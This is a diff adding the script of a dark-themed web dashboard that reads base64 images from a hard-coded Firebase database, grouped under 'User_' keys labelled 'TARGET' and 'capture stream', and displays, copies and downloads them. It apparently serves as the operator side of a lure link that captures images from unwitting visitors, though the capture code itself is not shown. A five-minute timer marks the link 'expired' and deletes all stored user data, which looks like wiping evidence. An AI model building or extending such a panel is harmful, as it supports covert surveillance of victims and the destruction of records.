+    <strong>5 Minutes timer server-synced</strong> ! 1- Open the link. 2- Complete the verification. 3- Come back and refresh.
+  </div>
+</div>
+
+<!-- CONTAINER -->
+<div id="data-container">
+  <div class="empty-state">
+    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1">
+      <rect x="2" y="3" width="20" height="14" rx="2"/>
+      <path d="M8 21h8M12 17v4M7 7h.01M11 7h.01M15 7h.01M7 11h10"/>
+    </svg>
+    <div class="empty-txt">Verifying Session Link...</div>
+  </div>
+</div>
+
+</div><!-- /wrapper -->
+
+<script>
+/* ══════════════════════════════════════════════
+   MATRIX RAIN
+══════════════════════════════════════════════ */
+(function(){
+  const cv = document.getElementById('matrix-bg');
+  const ctx = cv.getContext('2d');
+  const chars = '01アイウカキABCDEF0123456789><';
+  let cols, drops;
+  function init(){
+    cv.width = window.innerWidth;
+    cv.height = window.innerHeight;
+    cols = Math.floor(cv.width / 18);
+    drops = Array(cols).fill(1);
+  }
+  function draw(){
+    ctx.fillStyle = 'rgba(0,0,0,0.05)';
+    ctx.fillRect(0,0,cv.width,cv.height);
+    ctx.fillStyle = '#00ff46';
+    ctx.font = '12px Share Tech Mono';
+    for(let i=0;i<drops.length;i++){
+      ctx.fillText(chars[Math.floor(Math.random()*chars.length)], i*18, drops[i]*18);
+      if(drops[i]*18 > cv.height && Math.random()>0.975) drops[i]=0;
+      drops[i]++;
+    }
+  }
+  init();
+  setInterval(draw, 65);
+  window.addEventListener('resize', init);
+})();
+
+/* ══════════════════════════════════════════════
+   CLOCK + SESSION ID
+══════════════════════════════════════════════ */
+document.getElementById('sessId').textContent =
+  Math.random().toString(36).substring(2,10).toUpperCase();
+
+function updateClock(){
+  document.getElementById('liveClock').textContent =
+    new Date().toLocaleTimeString('en-GB',{hour12:false}) + ' UTC';
+}
+updateClock();
+setInterval(updateClock, 1000);
+
+/* ══════════════════════════════════════════════
+   CONFIG
+══════════════════════════════════════════════ */
+const FIREBASE_BASE       = 'https://ranger-shop-default-rtdb.firebaseio.com';
+const TOTAL_SECS          = 300; // 5 minutes
+const TIMER_EPOCH_KEY     = '_cipher_timer_epoch';
+const LINK_CHECK_INTERVAL_MS = 8000; // recheck link_status every 8s
+
+/* ══════════════════════════════════════════════
+   STATE
+══════════════════════════════════════════════ */
+let cycleStartEpoch  = null;  // ms, from Firebase
+let cdInterval       = null;  // setInterval handle for countdown
+let linkCheckTimer   = null;  // setInterval for polling link_status
+let isExpired        = false;
+let currentLinkStatus = null; // last known link_status value
+const decodedSrcMap  = {};    // uid → decoded data-uri
+
+/* ══════════════════════════════════════════════
+   OVERLAY HELPERS
+══════════════════════════════════════════════ */
+function showOverlay(id){
+  ['overlay-checking','overlay-standby','overlay-expired'].forEach(oid => {
+    const el = document.getElementById(oid);
+    if(el) el.classList.toggle('hidden', oid !== id);
+  });
+}
+function hideAllOverlays(){
+  ['overlay-checking','overlay-standby','overlay-expired'].forEach(oid => {
+    const el = document.getElementById(oid);
+    if(el) el.classList.add('hidden');
+  });
+}
+
+/* ══════════════════════════════════════════════
+   LINK STATUS BADGE UI
+══════════════════════════════════════════════ */
+function setLinkBadge(status){
+  const badge = document.getElementById('linkBadge');
+  const dot   = document.getElementById('link-dot');
+  const disp  = document.getElementById('linkStatusDisplay');
+  badge.className = 'link-status-badge';
+  if(status === 'active'){
+    badge.classList.add('active');
+    badge.textContent = 'LINK_ACTIVE';
+    dot.style.background = 'var(--green)';
+    dot.style.boxShadow  = '0 0 6px var(--green)';
+  } else if(status === 'expired'){
+    badge.classList.add('expired');
+    badge.textContent = 'LINK_EXPIRED';
+    dot.style.background = 'var(--red)';
+    dot.style.boxShadow  = '0 0 6px var(--red)';
+  } else {
+    badge.classList.add('checking');
+    badge.textContent = 'CHECKING...';
+    dot.style.background = 'var(--amber)';
+    dot.style.boxShadow  = '0 0 6px var(--amber)';
+  }
+  if(disp) disp.textContent = status || 'unknown';
+  if(disp) disp.style.color = status === 'active' ? 'var(--green)' : status === 'expired' ? 'var(--red)' : 'var(--amber)';
+}
+
+/* ══════════════════════════════════════════════
+   FIREBASE HELPERS
+══════════════════════════════════════════════ */
+async function fbGet(path){
+  const res = await fetch(`${FIREBASE_BASE}/${path}.json`);
+  if(!res.ok) throw new Error(`FB GET ${path} → ${res.status}`);
+  return res.json();
+}
+async function fbPut(path, value){
+  const res = await fetch(`${FIREBASE_BASE}/${path}.json`, {
+    method:'PUT',
+    headers:{'Content-Type':'application/json'},
+    body: JSON.stringify(value)
+  });
+  if(!res.ok) throw new Error(`FB PUT ${path} → ${res.status}`);
+  return res.json();
+}
+async function fbDelete(path){
+  const res = await fetch(`${FIREBASE_BASE}/${path}.json`, {method:'DELETE'});
+  if(!res.ok) throw new Error(`FB DELETE ${path} → ${res.status}`);
+}
+
+/* ══════════════════════════════════════════════
+   TIMER
+══════════════════════════════════════════════ */
+function getRemaining(){
+  if(!cycleStartEpoch) return TOTAL_SECS;
+  return Math.max(0, TOTAL_SECS - Math.floor((Date.now() - cycleStartEpoch) / 1000));
+}
+
+function renderCD(){
+  const rem  = getRemaining();
+  const m    = String(Math.floor(rem/60)).padStart(2,'0');
+  const s    = String(rem%60).padStart(2,'0');
+  const el   = document.getElementById('cdTimer');
+  const bar  = document.getElementById('cdBar');
+  const pct  = (rem / TOTAL_SECS) * 100;
+  el.textContent = `${m}:${s}`;
+  bar.style.width = pct + '%';
+  const urg = rem <= 30;
+  el.classList.remove('urg','paused');
+  bar.classList.remove('urg','paused');
+  if(urg){ el.classList.add('urg'); bar.classList.add('urg'); }
+}
+
+function setPhasUI(phase){
+  const lbl = document.getElementById('cdLabel');
+  const ph  = document.getElementById('cdPhase');
+  if(phase === 'monitor'){
+    lbl.textContent = 'Next Reset In';
+    ph.textContent  = 'MONITORING';
+  } else if(phase === 'reset'){
+    lbl.textContent = 'Resetting...';
+    ph.textContent  = 'PURGING DATA';
+  } else {
+    lbl.textContent = 'Session Timer';
+    ph.textContent  = 'LINK CHECK';
+  }
+}
+
+function startLocalCountdown(){
+  clearInterval(cdInterval);
+  setPhasUI('monitor');
+  renderCD();
+  cdInterval = setInterval(async () => {
+    if(isExpired) return;
+    renderCD();
+    if(getRemaining() <= 0){
+      clearInterval(cdInterval);
+      await triggerExpiry();
+    }
+  }, 1000);
+}
+
+async function loadOrInitTimer(){
+  // Try to read existing epoch from Firebase
+  try {
+    const epoch = await fbGet(`captured_images/${TIMER_EPOCH_KEY}`);
+    if(epoch && typeof epoch === 'number'){
+      cycleStartEpoch = epoch;
+      const rem = getRemaining();
+      if(rem <= 0){
+        // Timer already expired while user was away
+        await triggerExpiry();
+        return false; // signal: expired
+      }
+      // Resume from stored epoch — no reset
+      startLocalCountdown();
+      return true;
+    }
+  } catch(e){ /* Fall through: write new epoch */ }
+
+  // No existing epoch → write a fresh one NOW (link just became active)
+  cycleStartEpoch = Date.now();
+  try { await fbPut(`captured_images/${TIMER_EPOCH_KEY}`, cycleStartEpoch); } catch(e){}
+  startLocalCountdown();
+  return true;
+}
+
+/* ══════════════════════════════════════════════
+   EXPIRY / WIPE
+══════════════════════════════════════════════ */
+async function triggerExpiry(){
+  if(isExpired) return;
+  isExpired = true;
+  clearInterval(cdInterval);
+  clearInterval(linkCheckTimer);
+
+  setPhasUI('reset');
+  const el = document.getElementById('cdTimer');
+  el.textContent = '00:00';
+  el.className   = 'cd-timer urg';
+  document.getElementById('cdBar').style.width = '0%';
+
+  // Red flash effect
+  const fl = document.createElement('div');
+  fl.className = 'reset-flash';
+  document.body.appendChild(fl);
+  setTimeout(() => fl.remove(), 800);
+
+  // 1) Set link_status = "expired"
+  try { await fbPut('link_status', 'expired'); } catch(e){}
+
+  // 2) Delete all captured_images keys EXCEPT the timer epoch
+  //    — deletes all User_ nodes and any other data keys
+  try {
+    const allData = await fbGet('captured_images');
+    if(allData && typeof allData === 'object'){
+      const deletePromises = Object.keys(allData)
+        .filter(k => k !== TIMER_EPOCH_KEY)
+        .map(k => fbDelete(`captured_images/${k}`).catch(()=>{}));
+      await Promise.all(deletePromises);
+    }
+    // Clear the epoch so next session starts fresh
+    await fbDelete(`captured_images/${TIMER_EPOCH_KEY}`).catch(()=>{});
+  } catch(e){}
+
+  await delay(600);
+
+  setLinkBadge('expired');
+  document.getElementById('fetchBtn').disabled = true;
+  showOverlay('overlay-expired');
+}
+
+/* ══════════════════════════════════════════════
+   LINK STATUS CHECK
+══════════════════════════════════════════════ */
+async function checkLinkStatus(){
+  let status = null;
+  try { status = await fbGet('link_status'); } catch(e){ status = null; }
+
+  // Normalize: Firebase may return null, a string, or an object
+  if(typeof status !== 'string') status = status ? String(status) : null;
+  return status;
+}
+
+/* ══════════════════════════════════════════════
+   MAIN INIT FLOW
+══════════════════════════════════════════════ */
+async function init(){
+  showOverlay('overlay-checking');
+  setLinkBadge('checking');
+
+  let status = null;
+  try { status = await checkLinkStatus(); } catch(e){}
+
+  currentLinkStatus = status;
+  setLinkBadge(status);
+
+  if(status === 'active'){
+    // ── ACTIVE PATH ──
+    hideAllOverlays();
+    document.getElementById('fetchBtn').disabled = false;
+
+    // Load/init persistent server-synced timer
+    const timerOk = await loadOrInitTimer();
+    if(!timerOk) return; // expired on load
+
+    // Fetch images
+    await fetchData();
+
+    // Start polling link_status every 8s to detect external expiry changes
+    startLinkPolling();
+
+  } else if(status === 'expired'){
+    // Already expired externally
+    isExpired = true;
+    setLinkBadge('expired');
+    document.getElementById('fetchBtn').disabled = true;
+    showOverlay('overlay-expired');
+
+  } else {
+    // null, "inactive", anything else
+    showOverlay('overlay-standby');
+    document.getElementById('standby-status-val').textContent =
+      status ? `"${status}"` : 'null';
+    setLinkBadge('standby');
+
+    // Poll until it becomes active
+    startLinkPolling();
+  }
+}
+
+/* ══════════════════════════════════════════════
+   LINK POLLING
+   Polls Firebase /link_status every LINK_CHECK_INTERVAL_MS.
+   If it transitions to "active" → boot up.
+   If it transitions to "expired" → trigger expiry UI.
+══════════════════════════════════════════════ */
+function startLinkPolling(){
+  clearInterval(linkCheckTimer);
+  linkCheckTimer = setInterval(async () => {
+    if(isExpired) { clearInterval(linkCheckTimer); return; }
+
+    let newStatus = null;
+    try { newStatus = await checkLinkStatus(); } catch(e){ return; }
+    if(typeof newStatus !== 'string') newStatus = newStatus ? String(newStatus) : null;
+
+    if(newStatus === currentLinkStatus) return; // no change
+    currentLinkStatus = newStatus;
+    setLinkBadge(newStatus);
+
+    if(newStatus === 'active' && !isExpired){
+      // Link just became active — boot fully
+      clearInterval(linkCheckTimer);
+      hideAllOverlays();
+      document.getElementById('fetchBtn').disabled = false;
+      const timerOk = await loadOrInitTimer();
+      if(timerOk){
+        await fetchData();
+        startLinkPolling();
+      }
+    } else if(newStatus === 'expired'){
+      if(!isExpired) await triggerExpiry();
+    } else {
+      // Went from active to standby/null externally
+      clearInterval(cdInterval);
+      showOverlay('overlay-standby');
+      document.getElementById('standby-status-val').textContent =
+        newStatus ? `"${newStatus}"` : 'null';
+      document.getElementById('fetchBtn').disabled = true;
+      startLinkPolling();
+    }
+  }, LINK_CHECK_INTERVAL_MS);
+}
+
+/* ══════════════════════════════════════════════
+   FETCH DATA (images)
+   — Reads ALL User_ keys under captured_images/
+   — Each User_ contains img_0…img_N objects with a .data field (base64)
+   — Skips the internal _cipher_timer_epoch key
+══════════════════════════════════════════════ */
+async function fetchData(){
+  if(isExpired) return;
+
+  const container = document.getElementById('data-container');
+  const statsRow  = document.getElementById('statsRow');
+  const guideBnr  = document.getElementById('guideBanner');
+
+  setBtnLoading(true);
+
+  container.innerHTML = `
+    <div class="loading-state">
+      <div class="loader-ring"></div>
+      <div class="loader-txt">Establishing Secure Connection...</div>
+    </div>`;
+
+  try {
+    // Fetch entire captured_images node (all users at once)
+    const allData = await fbGet('captured_images');
+
+    setBtnLoading(false);
+
+    // Filter only User_ keys (skip timer epoch and any non-user key)
+    const userKeys = allData && typeof allData === 'object'
+      ? Object.keys(allData).filter(k => k.startsWith('User_'))
+      : [];
+
+    if(userKeys.length === 0){
+      // No user nodes at all → waiting state
+      showWaiting(container, statsRow, guideBnr,
+        'No active targets found under captured_images. Waiting for capture stream...');
+      return;
+    }
+
+    // Collect all image cards across all users
+    container.innerHTML = '';
+
+    let totalImages = 0;
+    let totalChars  = 0;
+    let animDelay   = 0;
+    let activeUsers = 0;
+
+    for(const userKey of userKeys){
+      const userData = allData[userKey];
+
+      // userData must be an object (holds img_0, img_1, …)
+      if(!userData || typeof userData !== 'object') continue;
+
+      // Collect valid image entries for this user
+      const imgEntries = Object.entries(userData).filter(([k, v]) => {
+        // Must not be the timer key and must have a base64 payload
+        if(k === TIMER_EPOCH_KEY) return false;
+        const b64 = (v && typeof v === 'object') ? v.data : (typeof v === 'string' ? v : null);
+        return b64 && b64.length > 10;
+      });
+
+      if(imgEntries.length === 0) continue;
+      activeUsers++;
+
+      // ── USER SECTION HEADER ──
+      const userHeader = document.createElement('div');
+      userHeader.style.cssText = `
+        grid-column: 1 / -1;
+        display: flex;
+        align-items: center;
+        gap: 10px;
+        padding: 8px 0 4px;
+        border-bottom: 1px solid rgba(0,255,70,0.07);
+        margin-bottom: 2px;
+      `;
+      userHeader.innerHTML = `
+        <div style="
+          display:flex;align-items:center;gap:6px;
+          font-size:7.5px;letter-spacing:0.28em;color:var(--muted);
+          text-transform:uppercase;
+        ">
+          <svg width="10" height="10" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+            <circle cx="12" cy="8" r="4"/>
+            <path d="M6 20v-1a6 6 0 0112 0v1"/>
+          </svg>
+          TARGET
+        </div>
+        <div style="
+          font-family:var(--display);font-size:10px;font-weight:700;
+          color:var(--green);letter-spacing:0.12em;
+          text-shadow:0 0 10px rgba(0,255,70,0.3);
+        ">${escHtml(userKey)}</div>
+        <div style="
+          margin-left:auto;font-size:7px;letter-spacing:0.2em;
+          color:rgba(0,245,255,0.5);border:1px solid rgba(0,245,255,0.15);
+          border-radius:3px;padding:2px 8px;
+        ">${imgEntries.length} FRAME${imgEntries.length !== 1 ? 'S' : ''}</div>
+      `;
+      container.appendChild(userHeader);
+
+      // ── RENDER IMAGE CARDS FOR THIS USER ──
+      for(const [imgKey, imgVal] of imgEntries){
+        const base64 = (imgVal && typeof imgVal === 'object') ? imgVal.data
+                     : (typeof imgVal === 'string' ? imgVal : null);
+        if(!base64) continue;
+
+        totalImages++;
+        totalChars += base64.length;
+        renderCard(userKey, imgKey, base64, animDelay);
+        animDelay += 55;
+      }
+    }
+
+    // If we found user keys but none had valid images
+    if(totalImages === 0){
+      showWaiting(container, statsRow, guideBnr,
+        'Target nodes detected but no frames received yet. Capture stream will appear automatically.');
+      return;
+    }
+
+    statsRow.style.display = 'grid';
+    guideBnr.style.display = 'flex';
+
+    document.getElementById('statTotal').textContent  = totalImages;
+    document.getElementById('statTarget').textContent = activeUsers + ' USER' + (activeUsers !== 1 ? 'S' : '');
+    document.getElementById('statSize').textContent   = fmtSize(totalChars);
+    document.getElementById('statTime').textContent   =
+      new Date().toLocaleTimeString('en-GB',{hour12:false});
+    document.getElementById('targetDisplay').textContent =
+      activeUsers + ' USER' + (activeUsers !== 1 ? 'S' : '');
+
+  } catch(err){
+    setBtnLoading(false);
+    container.innerHTML = `
+      <div class="err-block">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+          <path d="M10.29 3.86L1.82 18a2 2 0 001.71 3h16.94a2 2 0 001.71-3L13.71 3.86a2 2 0 00-3.42 0z"/>
+          <line x1="12" y1="9" x2="12" y2="13"/>
+          <line x1="12" y1="17" x2="12.01" y2="17"/>
+        </svg>
+        <div><strong>FETCH_ERROR:</strong> ${escHtml(err.message)}</div>
+      </div>`;
+  }
+}
+
+/* Shared "waiting / no images yet" state renderer */
+function showWaiting(container, statsRow, guideBnr, msg){
+  container.innerHTML = `
+    <div class="waiting-state">
+      <div class="waiting-ring">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5">
+          <path d="M4 16l4.586-4.586a2 2 0 012.828 0L16 16m-2-2l1.586-1.586a2 2 0 012.828 0L20 14M14 8h.01"/>
+          <rect x="3" y="3" width="18" height="18" rx="2"/>
+        </svg>
+      </div>
+      <div class="waiting-lbl">Awaiting Data Stream</div>
+      <div class="waiting-sub">${escHtml(msg)}</div>
+      <div class="waiting-dots">
+        <div class="waiting-dot"></div>
+        <div class="waiting-dot"></div>
+        <div class="waiting-dot"></div>
+      </div>
+    </div>`;
+  if(statsRow) statsRow.style.display = 'none';
+  if(guideBnr) guideBnr.style.display = 'none';
+}
+
+function manualFetch(){
+  if(isExpired) return;
+  fetchData();
+}
+
+function setBtnLoading(on){
+  const btn = document.getElementById('fetchBtn');
+  if(!btn) return;
+  if(on){
+    btn.classList.add('loading');
+    btn.innerHTML = `<svg class="rot" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" width="12" height="12"><path d="M1 4v6h6M23 20v-6h-6"/><path d="M20.49 9A9 9 0 005.64 5.64L1 10M23 14l-4.64 4.36A9 9 0 013.51 15"/></svg>Syncing...`;
+  } else {
+    btn.classList.remove('loading');
+    btn.innerHTML = `<svg class="rot" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" width="12" height="12"><path d="M1 4v6h6M23 20v-6h-6"/><path d="M20.49 9A9 9 0 005.64 5.64L1 10M23 14l-4.64 4.36A9 9 0 013.51 15"/></svg>Refresh`;
+  }
+}
+
+/* ══════════════════════════════════════════════
+   RENDER CARD
+══════════════════════════════════════════════ */
+function renderCard(targetId, imgKey, base64, animDelayMs){
+  const container = document.getElementById('data-container');
+  const uid       = `${targetId}_${imgKey}`.replace(/[^a-zA-Z0-9]/g,'_');
+  const pct       = Math.min((base64.length/500000)*100,100).toFixed(1);
+  const shortKey  = imgKey.substring(0,8).toUpperCase();
+  const sizeLabel = fmtSize(base64.length);
+  const now       = new Date().toLocaleTimeString('en-GB',{hour12:false});
+
+  const card = document.createElement('div');
+  card.className = 'img-card';
+  card.style.animationDelay = animDelayMs + 'ms';
+
+  card.innerHTML = `
+    <div class="card-img-area">
+      <div class="img-preview-wrap" id="wrap_${uid}">
+        <div class="img-skeleton" id="sk_${uid}">
+          <div class="sk-icon">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5">
+              <rect x="3" y="3" width="18" height="18" rx="2"/>
+              <circle cx="8.5" cy="8.5" r="1.5"/>
+              <polyline points="21 15 16 10 5 21"/>
+            </svg>
+          </div>
+          <div class="sk-bar-wrap">
+            <div class="sk-bar"></div>
+            <div class="sk-bar"></div>
+            <div class="sk-bar"></div>
+          </div>
+          <span class="sk-lbl">Decoding Stream...</span>
+        </div>
+        <img id="cimg_${uid}" alt="Captured Frame" style="position:absolute;inset:0;width:100%;height:100%;object-fit:cover;opacity:0;transition:opacity 0.5s">
+      </div>
+      <div class="card-img-overlay">
+        <div class="overlay-top">
+          <div class="img-badge">IMG_${shortKey}</div>
+          <button class="img-fullbtn" onclick="openLightbox('${uid}')" title="Fullscreen">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+              <path d="M8 3H5a2 2 0 00-2 2v3m18 0V5a2 2 0 00-2-2h-3m0 18h3a2 2 0 002-2v-3M3 16v3a2 2 0 002 2h3"/>
+            </svg>
+          </button>
+        </div>
+        <div class="overlay-bottom">
+          <span class="img-ts">${now}</span>
+          <span class="img-quality-badge">${sizeLabel}</span>
+        </div>
+      </div>
+    </div>
+    <div class="card-body">
+      <div class="card-id-row">
+        <span class="tag tag-tgt">TGT</span>
+        <span class="tag tag-img">IMG</span>
+        <span class="id-text">${escHtml(targetId.replace('User_',''))} / ${escHtml(imgKey)}</span>
+      </div>
+      <div class="code-sec">
+        <div class="cs-head">
+          <div class="cs-lbl">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><polyline points="16 18 22 12 16 6"/><polyline points="8 6 2 12 8 18"/></svg>
+            Base64 Payload
+          </div>
+        </div>
+        <div class="cs-code" id="code_${uid}">${escHtml(base64)}</div>
+      </div>
+      <div class="size-row">
+        <span class="sz-lbl">${base64.length.toLocaleString()} chars</span>
+        <div class="sz-bar"><div class="sz-fill" style="width:${pct}%"></div></div>
+        <span class="sz-val">${sizeLabel}</span>
+      </div>
+      <div class="action-row">
+        <button class="a-btn" id="cpbtn_${uid}" onclick="copyCode('${uid}')">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="9" y="9" width="13" height="13" rx="2"/><path d="M5 15H4a2 2 0 01-2-2V4a2 2 0 012-2h9a2 2 0 012 2v1"/></svg>
+          Copy Code
+        </button>
+        <button class="a-btn a-dl" onclick="dlImg('${uid}','${escHtml(imgKey)}')">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M21 15v4a2 2 0 01-2 2H5a2 2 0 01-2-2v-4"/><polyline points="7 10 12 15 17 10"/><line x1="12" y1="15" x2="12" y2="3"/></svg>
+          Save Image
+        </button>
+      </div>
+    </div>`;
+
+  container.appendChild(card);
+  autoDecodeImage(uid, base64);
+}
+
+/* ══════════════════════════════════════════════
+   AUTO DECODE IMAGE
+══════════════════════════════════════════════ */
+function autoDecodeImage(uid, base64){
+  const img = document.getElementById(`cimg_${uid}`);
+  const sk  = document.getElementById(`sk_${uid}`);
+  if(!img) return;
+
+  let src = base64.trim();
+  if(!src.startsWith('data:image')) src = 'data:image/jpeg;base64,' + src;
+  decodedSrcMap[uid] = src;
+
+  img.onload = () => {
+    img.style.opacity = '1';
+    if(sk){ sk.style.opacity = '0'; setTimeout(()=>{ if(sk) sk.style.display = 'none'; }, 450); }
+  };
+  img.onerror = () => {
+    if(sk) sk.innerHTML = `
+      <div class="img-err">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5">
+          <path d="M10.29 3.86L1.82 18a2 2 0 001.71 3h16.94a2 2 0 001.71-3L13.71 3.86a2 2 0 00-3.42 0z"/>
+          <line x1="12" y1="9" x2="12" y2="13"/>
+          <line x1="12" y1="17" x2="12.01" y2="17"/>
+        </svg>
+        <span class="img-err-txt">Decode Failed</span>
+      </div>`;
+  };
+  img.src = src;
+}
+
+/* ══════════════════════════════════════════════
+   LIGHTBOX
+══════════════════════════════════════════════ */
+function openLightbox(uid){
+  const src = decodedSrcMap[uid];
+  if(!src) return;
+  document.getElementById('lightboxImg').src = src;
+  document.getElementById('lightboxInfo').textContent =
+    `IMG_${uid.substring(0,14).toUpperCase()} // CIPHER SECURE VIEW`;
+  document.getElementById('lightbox').classList.add('active');
+  document.body.style.overflow = 'hidden';
+}
+function closeLightbox(e){
+  if(e && e.target !== document.getElementById('lightbox') &&
+     !e.target.classList.contains('lightbox-close')) return;
+  document.getElementById('lightbox').classList.remove('active');
+  document.body.style.overflow = '';
+}
+document.addEventListener('keydown', e => {
+  if(e.key === 'Escape'){ document.getElementById('lightbox').classList.remove('active'); document.body.style.overflow=''; }
+});
+
+/* ══════════════════════════════════════════════
+   COPY / DOWNLOAD
+══════════════════════════════════════════════ */
+function copyCode(uid){
+  const text = document.getElementById(`code_${uid}`).innerText;
+  const btn  = document.getElementById(`cpbtn_${uid}`);
+  const done = ok => {
+    if(!ok) return;
+    btn.classList.add('copied');
+    btn.innerHTML = `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" width="10" height="10"><polyline points="20 6 9 17 4 12"/></svg>Copied!`;
+    setTimeout(()=>{
+      btn.classList.remove('copied');
+      btn.innerHTML = `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" width="10" height="10"><rect x="9" y="9" width="13" height="13" rx="2"/><path d="M5 15H4a2 2 0 01-2-2V4a2 2 0 012-2h9a2 2 0 012 2v1"/></svg>Copy Code`;
+    }, 2200);
+  };
+  if(navigator.clipboard && window.isSecureContext){
+    navigator.clipboard.writeText(text).then(()=>done(true)).catch(()=>fbCopy(text,done));
+  } else { fbCopy(text,done); }
+}
+function fbCopy(text,cb){
+  const ta = document.createElement('textarea');
+  ta.value = text; ta.style.cssText='position:fixed;opacity:0';
+  document.body.appendChild(ta); ta.select();
+  try{ document.execCommand('copy'); cb(true); }catch{ cb(false); }
+  document.body.removeChild(ta);
+}
+function dlImg(uid, name){
+  const src = decodedSrcMap[uid];
+  if(src){ doDownload(src, name); return; }
+  const codeEl = document.getElementById(`code_${uid}`);
+  if(!codeEl) return;
+  let s = codeEl.innerText.trim();
+  if(!s.startsWith('data:image')) s = 'data:image/jpeg;base64,' + s;
+  doDownload(s, name);
+}
+function doDownload(src, name){
+  const a = document.createElement('a');
+  a.href = src;
+  a.download = (name||'capture') + '.jpg';
+  a.click();
+}
+
+/* ══════════════════════════════════════════════
+   HELPERS
+══════════════════════════════════════════════ */
+function fmtSize(chars){
+  const b = Math.round(chars * 0.75);
+  if(b < 1024) return b + ' B';
+  if(b < 1048576) return (b/1024).toFixed(1) + ' KB';
+  return (b/1048576).toFixed(2) + ' MB';
+}
+function escHtml(s){
+  return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;');
+}
+function delay(ms){ return new Promise(r => setTimeout(r, ms)); }
+
+/* ══════════════════════════════════════════════
+   BOOT
+══════════════════════════════════════════════ */
+window.onload = () => init();
+</script>
+</body>
+</html>
